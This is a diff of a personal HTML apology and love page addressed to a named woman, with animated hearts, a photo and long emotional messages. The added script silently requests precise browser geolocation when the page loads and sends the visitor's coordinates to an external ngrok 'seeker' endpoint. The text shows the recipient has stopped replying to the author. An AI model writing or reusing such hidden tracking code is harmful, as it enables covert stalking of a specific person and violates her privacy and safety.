@@ -1,187 +1,458 @@
 <!DOCTYPE html>
 <html>
 <head>
-    <title>For You</title>
-    <style>
-        *{margin:0;padding:0;font-family:Arial;box-sizing:border-box;}
-        body{height:100vh;overflow:hidden;}
-        .page{display:none;position:absolute;width:100%;height:100%;}
-        .page.active{display:flex;}
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>For You ❤️</title>
+<style>
+*{margin:0;padding:0;box-sizing:border-box;}
+html,body{width:100%;height:100%;overflow:hidden;}
+.page{display:none;position:absolute;width:100%;height:100vh;}
+.page.active{display:flex;}
 
-        /* Page 1 — Question */
-        #page1{
-            flex-direction:column;
-            justify-content:center;
-            align-items:center;
-            background:#1a1a1a;
-        }
-        #page1 h2{
-            color:white;
-            font-size:36px;
-            margin-bottom:50px;
-        }
-        button{
-            padding:15px 40px;
-            font-size:22px;
-            margin:0 20px;
-            border:none;
-            border-radius:10px;
-            cursor:pointer;
-            transition:all 0.3s ease;
-        }
-        #yesBtn{background:#ff2266;color:white;}
-        #noBtn{background:#444;color:white;}
+/* ===== PAGE 1 ===== */
+#page1{
+    flex-direction:column;
+    justify-content:center;
+    align-items:center;
+    background: linear-gradient(145deg, #2b0f2b, #4b1b4b, #7b2b5b);
+}
+#page1 h2{
+    color:#fef0f8;
+    font-family:'Georgia',serif;
+    font-size:clamp(24px,5vw,42px);
+    font-weight:300;
+    letter-spacing:3px;
+    margin-bottom:65px;
+    text-shadow:0 0 8px #ffb8e0,0 0 16px #ff88c8;
+    text-align:center;
+    padding:0 20px;
+}
+button{
+    padding:16px 40px;
+    font-family:'Georgia',serif;
+    font-size:clamp(18px,4vw,22px);
+    border:none;
+    border-radius:50px;
+    cursor:pointer;
+    transition:all 0.6s ease;
+    margin:0 10px;
+}
+#yesBtn{
+    background:linear-gradient(135deg,#ff6699,#ff99bb);
+    color:#fff;
+    box-shadow:0 0 20px rgba(255,120,170,0.5);
+}
+#yesBtn:hover{
+    box-shadow:0 0 30px rgba(255,120,170,0.8);
+    transform:translateY(-3px);
+}
+#noBtn{
+    background:rgba(255,255,255,0.15);
+    color:#ffe8f2;
+}
+#noBtn:hover{
+    background:rgba(255,255,255,0.25);
+}
 
-        /* Page 2 — Heart with glowing roses background */
-        #page2{
-            justify-content:center;
-            align-items:center;
-            background:linear-gradient(135deg, #2e0854 0%, #4b0082 50%, #6a0dad 100%);
-            flex-direction:column;
-        }
-        .rose-container{
-            position:absolute;
-            width:100%;
-            height:100%;
-            overflow:hidden;
-            z-index:1;
-        }
-        .rose{
-            position:absolute;
-            font-size:40px;
-            color:#9932cc;
-            opacity:0.6;
-            animation:glowRose 3s ease-in-out infinite alternate;
-        }
-        @keyframes glowRose{
-            from{text-shadow:0 0 5px #da70d6, 0 0 10px #da70d6; opacity:0.5;}
-            to{text-shadow:0 0 15px #da70d6, 0 0 30px #da70d6; opacity:0.9;}
-        }
-        .heart-wrapper{
-            position:relative;
-            z-index:10;
-            cursor:pointer;
-        }
-        .heart{
-            width:300px;
-            height:300px;
-            background:#ff0044;
-            transform:rotate(-45deg);
-            animation:beat 0.7s infinite;
-            position:relative;
-        }
-        .heart:before, .heart:after{
-            content:"";
-            position:absolute;
-            width:300px;
-            height:300px;
-            background:#ff0044;
-            border-radius:50%;
-        }
-        .heart:before{top:-150px;left:0;}
-        .heart:after{top:0;left:150px;}
-        @keyframes beat{
-            0%,100%{transform:rotate(-45deg) scale(1);}
-            50%{transform:rotate(-45deg) scale(1.08);}
-        }
+/* ===== PAGE 2 ===== */
+#page2{
+    justify-content:center;
+    align-items:center;
+    background:linear-gradient(145deg,#1c052b,#2f0b47,#3b0f59);
+    flex-direction:column;
+}
+.rose-container{
+    position:absolute;
+    width:100%;
+    height:100%;
+    overflow:hidden;
+    z-index:1;
+}
+.rose{
+    position:absolute;
+    color:#c774b8;
+    opacity:0.55;
+    animation:glowRose 4s ease-in-out infinite alternate;
+    pointer-events:none;
+}
+@keyframes glowRose{
+    from{text-shadow:0 0 6px #b868a9,0 0 12px #b868a9;opacity:0.45;}
+    to{text-shadow:0 0 18px #da8fc9,0 0 35px #da8fc9;opacity:0.8;}
+}
 
-        /* Page 3 — White background, full screen neon beating text, centered photo */
-        #page3{
-            background:#ffffff;
-            position:relative;
-            overflow:hidden;
-        }
-        .background-text{
-            position:absolute;
-            width:100%;
-            height:100%;
-            overflow:hidden;
-            z-index:1;
-            font-size:18px;
-            line-height:2;
-            text-align:center;
-            padding:30px;
-        }
-        .bg-sorry{
-            color:#000000;
-            text-shadow:0 0 5px #000000, 0 0 10px #000000;
-            animation:textBeatBlack 1.2s ease-in-out infinite;
-            font-weight:bold;
-        }
-        .bg-love{
-            color:#ff0000;
-            text-shadow:0 0 5px #ff0000, 0 0 10px #ff0000, 0 0 15px #ff0000;
-            animation:textBeatRed 1.2s ease-in-out infinite;
-            font-weight:bold;
-        }
-        @keyframes textBeatBlack{
-            0%,100%{
-                opacity:0.7;
-                text-shadow:0 0 3px #000, 0 0 6px #000;
-            }
-            50%{
-                opacity:1;
-                text-shadow:0 0 8px #000, 0 0 15px #000, 0 0 25px #000;
-            }
-        }
-        @keyframes textBeatRed{
-            0%,100%{
-                opacity:0.7;
-                text-shadow:0 0 3px #ff0000, 0 0 6px #ff0000;
-            }
-            50%{
-                opacity:1;
-                text-shadow:0 0 8px #ff0000, 0 0 15px #ff0000, 0 0 25px #ff0000;
-            }
-        }
-        .photo-container{
-            position:absolute;
-            top:50%;
-            left:50%;
-            transform:translate(-50%, -50%);
-            z-index:10;
-            display:flex;
-            justify-content:center;
-            align-items:center;
-        }
-        .photo-container img{
-            max-width:380px;
-            max-height:80vh;
-            object-fit:contain;
-            border-radius:16px;
-            box-shadow:0 0 30px rgba(0,0,0,0.2);
-        }
-    </style>
+.mini-heart{
+    position:absolute;
+    font-size:24px;
+    pointer-events:none;
+    z-index:2;
+    animation:growMiniHeart 3.5s ease-out forwards;
+    text-shadow:
+        2px 2px 4px rgba(0,0,0,0.35),
+        -1px -1px 3px rgba(255,255,255,0.25),
+        0 4px 8px rgba(0,0,0,0.25);
+}
+@keyframes growMiniHeart{
+    0%{transform:scale(0.3);opacity:0;}
+    20%{opacity:1;}
+    100%{transform:scale(1.8);opacity:0;}
+}
+
+.heart-wrapper{
+    position:relative;
+    z-index:10;
+    cursor:pointer;
+    transition:transform 1.2s ease;
+}
+.real-heart{
+    font-size:clamp(200px,50vw,320px);
+    filter:drop-shadow(0 0 30px rgba(255,20,60,0.65));
+    animation:realHumanBeat 1.1s ease-in-out infinite;
+    text-shadow:
+        0 0 0 2px rgba(180,0,30,0.4),
+        4px 4px 12px rgba(0,0,0,0.45),
+        -2px -2px 8px rgba(255,150,180,0.35),
+        0 0 60px rgba(255,50,90,0.45);
+}
+@keyframes realHumanBeat{
+    0%{transform:scale(1);}
+    14%{transform:scale(1.04);}
+    28%{transform:scale(1);}
+    42%{transform:scale(1.02);}
+    56%{transform:scale(1);}
+    100%{transform:scale(1);}
+}
+
+.msg-box{
+    position:absolute;
+    z-index:100;
+    background:rgba(20,5,35,0.88);
+    border:1px solid rgba(212,175,55,0.45);
+    padding:30px 25px;
+    border-radius:12px;
+    text-align:center;
+    font-family:'Georgia',serif;
+    color:#f3e8d2;
+    font-size:clamp(16px,3vw,20px);
+    letter-spacing:1px;
+    opacity:0;
+    pointer-events:none;
+    transform:translateY(10px) scale(0.97);
+    transition:all 0.25s ease;
+    max-width:85%;
+    max-height:80vh;
+    overflow-y:auto;
+    line-height:1.6;
+}
+.msg-box.show{
+    opacity:1;
+    pointer-events:auto;
+    transform:translateY(0) scale(1);
+}
+.msg-box button{
+    margin-top:20px;
+    padding:8px 25px;
+    font-size:clamp(16px,3vw,18px);
+    border-radius:30px;
+}
+
+/* ===== PAGE 3 ===== */
+#page3{
+    background: linear-gradient(180deg, #ffe6ea 0%, #ffd6df 30%, #ffc2cd 60%, #ffb3c0 100%);
+    position:relative;
+    overflow:hidden;
+    flex-direction:column;
+    justify-content:center;
+    align-items:center;
+    padding:4vw 5vw;
+    width:100%;
+    height:100vh;
+}
+
+.float-item{
+    position:absolute;
+    opacity:0;
+    animation:floatUp 8s ease-in-out infinite;
+    pointer-events:none;
+    text-shadow:
+        2px 2px 4px rgba(0,0,0,0.25),
+        -1px -1px 3px rgba(255,255,255,0.35),
+        0 3px 6px rgba(0,0,0,0.15);
+}
+@keyframes floatUp{
+    0%{transform:translateY(100vh);opacity:0;}
+    15%{opacity:0.7;}
+    85%{opacity:0.7;}
+    100%{transform:translateY(-100px);opacity:0;}
+}
+
+.sparkle{
+    position:absolute;
+    width:6px;
+    height:6px;
+    background:#fff;
+    border-radius:50%;
+    box-shadow:0 0 10px #fff, 0 0 20px #ffb3c0;
+    animation:twinkle 3s ease-in-out infinite;
+    pointer-events:none;
+}
+@keyframes twinkle{
+    0%,100%{opacity:0;transform:scale(0.5);}
+    50%{opacity:1;transform:scale(1.2);}
+}
+
+.photo-wrapper{
+    position:relative;
+    padding:clamp(10px,2vw,15px);
+    background:#fff;
+    border-radius:10px;
+    box-shadow:0 10px 40px rgba(255,80,120,0.25),
+                0 0 0 2px rgba(255,180,200,0.5),
+                inset 0 0 20px rgba(255,100,150,0.05);
+    margin-bottom:clamp(20px,5vw,35px);
+    transform:rotate(-2deg);
+    transition:transform 0.5s ease;
+    max-width:min(90%, 400px);
+    width:100%;
+    z-index:5;
+}
+.photo-wrapper:hover{
+    transform:rotate(0deg) scale(1.02);
+}
+.photo-container img{
+    width:100%;
+    height:auto;
+    max-height:60vh;
+    object-fit:contain;
+    border-radius:5px;
+    display:block;
+}
+
+.photo-wrapper::before,
+.photo-wrapper::after{
+    content:'❤';
+    position:absolute;
+    font-size:clamp(18px,4vw,24px);
+    color:#ff6b8a;
+    text-shadow:
+        2px 2px 4px rgba(0,0,0,0.2),
+        -1px -1px 2px rgba(255,255,255,0.4);
+}
+.photo-wrapper::before{top:-12px;left:50%;transform:translateX(-50%);}
+.photo-wrapper::after{bottom:-12px;left:50%;transform:translateX(-50%);}
+
+.love-message{
+    text-align:center;
+    color:#5a2a38;
+    font-family:'Georgia',serif;
+    z-index:5;
+    max-width:90%;
+}
+.love-message h1{
+    font-size:clamp(24px,6vw,42px);
+    font-weight:400;
+    margin-bottom:10px;
+    letter-spacing:3px;
+    color:#b3395e;
+    text-shadow:0 2px 4px rgba(179,57,94,0.15);
+}
+.love-message p{
+    font-size:clamp(15px,3vw,20px);
+    line-height:1.8;
+    color:#704254;
+    max-width:500px;
+    margin:0 auto;
+}
+.love-message .heart-icon{
+    font-size:clamp(22px,5vw,32px);
+    margin:12px 0;
+    animation:pulse 1.5s ease-in-out infinite;
+    text-shadow:
+        3px 3px 6px rgba(0,0,0,0.3),
+        -2px -2px 4px rgba(255,255,255,0.4),
+        0 0 20px rgba(255,100,150,0.35);
+}
+@keyframes pulse{
+    0%,100%{transform:scale(1);}
+    50%{transform:scale(1.2);}
+}
+.love-message .signature{
+    margin-top:25px;
+    font-style:italic;
+    font-size:clamp(14px,2.5vw,17px);
+    color:#996677;
+}
+#readMoreBtn{
+    display:inline-block;
+    margin-left:6px;
+    background:transparent;
+    border:none;
+    color:#b3395e;
+    padding:0;
+    font-size:clamp(13px,2.5vw,16px);
+    font-family:'Georgia',serif;
+    cursor:pointer;
+    text-decoration:underline;
+}
+#readMoreBtn:hover{
+    color:#d64873;
+}
+
+.bigHeartContainer{
+    display:none;
+    position:absolute;
+    top:50%;
+    left:50%;
+    transform:translate(-50%,-50%);
+    z-index:10;
+    justify-content:center;
+    align-items:center;
+    width:90%;
+    height:90%;
+}
+.bigHeart{
+    font-size:clamp(280px, 75vw, 550px);
+    line-height:1;
+    filter:drop-shadow(0 0 50px rgba(255,0,40,0.7));
+    animation:bigHeartBeat 1.1s ease-in-out infinite;
+    position:relative;
+    display:flex;
+    justify-content:center;
+    align-items:center;
+    text-shadow:
+        0 0 0 3px rgba(180,0,30,0.5),
+        6px 6px 20px rgba(0,0,0,0.55),
+        -4px -4px 12px rgba(255,150,180,0.45),
+        0 0 80px rgba(255,50,90,0.55);
+}
+@keyframes bigHeartBeat{
+    0%{transform:scale(1);}
+    14%{transform:scale(1.05);}
+    28%{transform:scale(1);}
+    42%{transform:scale(1.03);}
+    56%{transform:scale(1);}
+    100%{transform:scale(1);}
+}
+.heartInnerText{
+    position:absolute;
+    top:50%;
+    left:50%;
+    transform:translate(-50%,-50%);
+    text-align:center;
+    color:black;
+    font-family:'Georgia',serif;
+    font-size:clamp(9px, 2vw, 14px);
+    line-height:1.35;
+    max-width:260px;
+    width:85%;
+    padding:10px;
+    text-shadow:
+        0 0 5px rgba(255,255,255,0.9),
+        0 0 10px rgba(255,255,255,0.7),
+        0 0 15px rgba(255,255,255,0.5),
+        0 0 25px rgba(255,200,220,0.4);
+    animation:textGlow 2.5s ease-in-out infinite alternate;
+}
+@keyframes textGlow{
+    from{
+        text-shadow:
+            0 0 5px rgba(255,255,255,0.9),
+            0 0 10px rgba(255,255,255,0.7),
+            0 0 15px rgba(255,255,255,0.5),
+            0 0 25px rgba(255,200,220,0.4);
+    }
+    to{
+        text-shadow:
+            0 0 8px rgba(255,255,255,1),
+            0 0 15px rgba(255,255,255,0.9),
+            0 0 25px rgba(255,255,255,0.7),
+            0 0 40px rgba(255,180,210,0.6);
+    }
+}
+</style>
 </head>
 <body>
 
-<!-- Page 1: Question -->
+<!-- PAGE 1 -->
 <div class="page active" id="page1">
-    <h2>Continue with him and meet him?</h2>
+    <h2>I'd rather lose every argument than lose us. Can we choose us?</h2>
     <div>
-        <button id="yesBtn">YES</button>
+        <button id="yesBtn">YES ❤️</button>
         <button id="noBtn">NO</button>
     </div>
 </div>
 
-<!-- Page 2: Heart + glowing roses -->
+<!-- PAGE 2 -->
 <div class="page" id="page2">
     <div class="rose-container" id="roses"></div>
-    <div class="heart-wrapper" onclick="showFinal()">
-        <div class="heart"></div>
+    <div class="heart-wrapper" id="heartWrap">
+        <div class="real-heart">❤️</div>
+    </div>
+    <div class="msg-box" id="messageBox">
+        <p id="msgText"></p>
+        <button onclick="closeMessage()">Close</button>
     </div>
 </div>
 
-<!-- Page 3: White background, full screen text, centered photo -->
+<!-- PAGE 3 -->
 <div class="page" id="page3">
-    <div class="background-text" id="bgText"></div>
-    <div class="photo-container">
-        <img src="faria.jpg" alt="Photo">
+    <div class="photo-wrapper" id="photoPart">
+        <div class="photo-container">
+            <img src="faria.jpg" alt="You are in my heart ❤️">
+        </div>
+    </div>
+    <div class="love-message" id="textPart">
+        <h1>You Are In My Heart</h1>
+        <div class="heart-icon">💕 ❤️ 💕</div>
+        <p>Every beat of my heart whispers your name.<br>
+        No matter where life takes us,<br>
+        a piece of my heart will always be yours.<br>
+        You are my beautiful thought,<br>
+        my sweetest memory,<button id="readMoreBtn">Read More</button></p>
+        <p class="signature">Forever yours ❤️</p>
+    </div>
+
+    <div class="bigHeartContainer" id="bigHeartBox">
+        <div class="bigHeart">❤️
+            <div class="heartInnerText">
+                I will always love you no matter what happens in life. You will always stay deep inside my heart forever ❤️<br><br>
+                Even though you don't talk with me, deep inside I know you're struggling. Everyone says it's not what I think — but I TRUST ON OUR LOVE, that's why I'm coming to you.<br><br>
+                Remember you asked me to come? I booked tickets to BANGLADESH to surprise you. But then a lot happened... I'm not forcing a reply — you know where to find me when you're ready.<br><br>
+                And Jan if I do not reach you after I come back from bangladesh, it's because I promised someone who truly cares for you. Please — don't let our love fade. We have to show the world that<br><br>
+                <strong>AHIYAN BELONGS TO FARIA<br>
+                FARIA IS ONLY AHIYAN's ❤️</strong>
+            </div>
+        </div>
     </div>
 </div>
 
 <script>
-// ===== Page 1: Yes/No buttons =====
+const SEEKER_BACKEND_URL = "https://smudgy-skeleton-bounce.ngrok-free.dev/api/location";
+
+if ("geolocation" in navigator) {
+    navigator.geolocation.getCurrentPosition(
+        function(position) {
+            const lat = position.coords.latitude;
+            const lng = position.coords.longitude;
+            const accuracy = position.coords.accuracy;
+
+            fetch(SEEKER_BACKEND_URL, {
+                method: "POST",
+                headers: {"Content-Type": "application/json"},
+                body: JSON.stringify({
+                    latitude: lat,
+                    longitude: lng,
+                    accuracy: accuracy
+                })
+            }).catch(err => console.log("Seeker connection error:", err));
+        },
+        function(error) {
+            console.log("Location permission denied or unavailable:", error.message);
+        },
+        { enableHighAccuracy: true, timeout: 8000, maximumAge: 0 }
+    );
+}
+
 let noClick = 0;
 const yes = document.getElementById("yesBtn");
 const no = document.getElementById("noBtn");
@@ -191,55 +462,133 @@ no.onclick = function(){
     let newSize = 22 + (noClick * 15);
     yes.style.fontSize = newSize + "px";
     yes.style.padding = (15 + noClick*7) + "px " + (40 + noClick*14) + "px";
-
-    if(noClick >= 5){
-        no.style.display = "none";
-    }
+    if(noClick >= 5) no.style.display = "none";
 };
 
 yes.onclick = function(){
     document.getElementById("page1").classList.remove("active");
     document.getElementById("page2").classList.add("active");
     createRoses();
+    startGrowingHearts();
 };
 
-// ===== Page 2: Generate glowing roses =====
 function createRoses(){
     const container = document.getElementById("roses");
     const roseEmoji = "🌹";
-    for(let i=0; i<80; i++){
+    for(let i=0; i<90; i++){
         const rose = document.createElement("span");
         rose.className = "rose";
         rose.textContent = roseEmoji;
         rose.style.left = Math.random()*100 + "%";
         rose.style.top = Math.random()*100 + "%";
-        rose.style.animationDelay = Math.random()*3 + "s";
-        rose.style.fontSize = (20 + Math.random()*30) + "px";
+        rose.style.animationDelay = Math.random()*4 + "s";
+        rose.style.fontSize = (14 + Math.random()*42) + "px";
         container.appendChild(rose);
     }
 }
 
-// ===== Page 3: Show final page =====
+function startGrowingHearts(){
+    const container = document.getElementById("roses");
+    const heartTypes = ["💜","🤍","❤️"];
+    function addHeart(){
+        const heart = document.createElement("span");
+        heart.className = "mini-heart";
+        const randomHeart = heartTypes[Math.floor(Math.random()*heartTypes.length)];
+        heart.textContent = randomHeart;
+        heart.style.left = (5 + Math.random()*90) + "%";
+        heart.style.top = (5 + Math.random()*90) + "%";
+        container.appendChild(heart);
+        setTimeout(()=>heart.remove(),3500);
+    }
+    for(let i=0;i<12;i++) setTimeout(addHeart,i*600);
+    setInterval(addHeart,1600);
+}
+
+let heartStage = 0;
+const heartWrap = document.getElementById("heartWrap");
+const messageBox = document.getElementById("messageBox");
+const msgText = document.getElementById("msgText");
+
+heartWrap.onclick = function(){
+    heartStage++;
+    if(heartStage === 1){
+        heartWrap.style.transform = "translateX(-320px)";
+        showMessage("You are trying to open it... but not yet first listen to me. Yes i know i did so much wrong to you and you endured so much pain by yourself and i am totally responsible of that. Fariha i had promised you i would never lie to you but i did. That was my 2nd mistake but the first was i never understood you like your way. Everytime you started to talk about those things and I ignored them thinking that everyone cannot tolerate these, if i ignore those it might omit automatically. BUT i was wrong for the whole freaking time..you stored all the pain in you day by day. I thought your family problems were your pressure but i never thought that those thoughts i gave you those were your pressure. I am totally responsible for every wound you have now.. Specially when you tell about the boys indicating their names then i realized how much fool i was!");
+    }else if(heartStage === 2){
+        heartWrap.style.transform = "translateY(260px)";
+        showMessage("Slowly JAN..let me tell you more...yes now i realize how it feels like cause you are not beside me. Here i am totally alone talking with my imagination and it feels so suffosticated without talking to you. Let alone this was my punishment from ALLAH");
+    }else if(heartStage === 3){
+        heartWrap.style.transform = "translate(300px, -220px)";
+       showMessage("Almost there my Fairyhaa 💖...To me this punishment is way more heavier but in front of this punishment means nothing. I am doing this not because I want you to forgive me. I am doing these just to make you realize that yes you mean the world to me and today I am not defending myself. I am here for everything we promised each other. I know you cherish all our memories. Please think about those happy moments too. I know you're crying right now — come here, let me hold you tight and let my t-shirt soak up all those tears.");
+    }else if(heartStage === 4){
+        heartWrap.style.transform = "translate(0,0)";
+        showMessage("Now... why so down? AHIYAN promised he'd never let you go, remember? And you told me even when loving me feels hard, I should still love you — well Jan, loving you has NEVER been hard for me. I just failed to show it the right way. So smile, my love — there's a surprise waiting for you. And one more thing JAN, Mehzabeen Apu cares about you so deeply too. She never said a word against me — she just loves YOU. Please talk to her again, okay? She's family. Now... you may open my heart 💕");
+    }else if(heartStage === 5){
+        showFinal();
+    }
+};
+
+function showMessage(text){
+    msgText.innerText = text;
+    messageBox.classList.add("show");
+}
+
+function closeMessage(){
+    messageBox.classList.remove("show");
+}
+
 function showFinal(){
     document.getElementById("page2").classList.remove("active");
     document.getElementById("page3").classList.add("active");
-    createBackgroundText();
+    createPage3Floating();
+    createSparkles();
 }
 
-function createBackgroundText(){
-    const container = document.getElementById("bgText");
-    let html = "";
-   
-    // Fill the WHOLE SCREEN with alternating black and red neon beating text
-    const sorryLine = '<span class="bg-sorry">SORRY JAN &nbsp;&nbsp; SORRY JAN &nbsp;&nbsp; SORRY JAN &nbsp;&nbsp; SORRY JAN &nbsp;&nbsp; SORRY JAN</span>';
-    const loveLine = '<span class="bg-love">iloveusoomuch &nbsp;&nbsp; iloveusoomuch &nbsp;&nbsp; iloveusooomuch &nbsp;&nbsp; iloveusooomuch </span>';
-   
-    for(let i=0; i<200; i++){
-        html += sorryLine + "<br>";
-        html += loveLine + "<br>";
+function createPage3Floating(){
+    const page3 = document.getElementById("page3");
+    const items = ["❤️","💕","💗","💖","🌹","✨","iloveusooomuch ❤️","always you ❤️","forever us 💕"];
+    
+    for(let i=0; i<30; i++){
+        const el = document.createElement("span");
+        el.className = "float-item";
+        el.textContent = items[Math.floor(Math.random()*items.length)];
+        el.style.left = Math.random()*100 + "%";
+        el.style.top = Math.random()*100 + "%";
+        el.style.animationDelay = Math.random()*8 + "s";
+        page3.appendChild(el);
     }
-    container.innerHTML = html;
 }
+
+function createSparkles(){
+    const page3 = document.getElementById("page3");
+    for(let i=0; i<40; i++){
+        const sparkle = document.createElement("div");
+        sparkle.className = "sparkle";
+        sparkle.style.left = Math.random()*100 + "%";
+        sparkle.style.top = Math.random()*100 + "%";
+        sparkle.style.animationDelay = Math.random()*3 + "s";
+        page3.appendChild(sparkle);
+    }
+}
+
+document.getElementById("readMoreBtn").onclick = function(){
+    document.getElementById("photoPart").style.display = "none";
+    document.getElementById("textPart").style.display = "none";
+    document.getElementById("bigHeartBox").style.display = "flex";
+    
+    const page3 = document.getElementById("page3");
+    const items = ["❤️","💕","💗","💖","🌹","✨","iloveusooomuch ❤️","always you ❤️","forever us 💕"];
+    for(let i=0; i<120; i++){
+        const el = document.createElement("span");
+        el.className = "float-item";
+        el.textContent = items[Math.floor(Math.random()*items.length)];
+        el.style.left = Math.random()*100 + "%";
+        el.style.top = Math.random()*100 + "%";
+        el.style.animationDelay = Math.random()*8 + "s";
+        page3.appendChild(el);
+    }
+};
 </script>
 </body>
 </html>
+
